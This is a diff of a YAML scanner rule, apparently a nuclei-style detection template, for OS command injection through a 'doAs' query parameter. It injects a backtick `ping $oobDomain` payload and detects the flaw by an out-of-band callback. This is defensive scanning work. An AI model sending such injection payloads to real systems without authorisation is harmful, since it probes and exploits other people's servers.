@@ -7,21 +7,22 @@ Enabled: true
 Level: high
 RequestConfigs:
   - Method: GET
-    Url: '/?doAs=`ping%20$oobDomain`'
+    Url: /?doAs=`ping%20$oobDomain`
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: 'nuclei 语料路径请求（已归一化）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    ExecuteCondition: isNotEmpty($oobDomain)
+    Remark: doAs 参数未过滤即拼入 shell 命令，反引号命令替换触发 ping 反连域名（原规则匹配 all 部位含 http/dns，任何页面必命中）
 MatchRules:
-  - MatchType: text
-    ResponseIndex: -1
-    Target: all
-    Condition: contains_any
-    Content: |-
-      http
-      dns
+  - MatchType: oob
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: ""
+    OobWaitMs: 8000
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 75
+Confidence: 70
 Author: TestSecScan
 CweId: 'CWE-78'
 CvssScore: '8.6'
@@ -38,6 +39,7 @@ Solution: |-
   禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  判定依据：反连平台收到目标发起的 ping（DNS）回连
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=119594
 PocType: yaml
 PocNum: 1
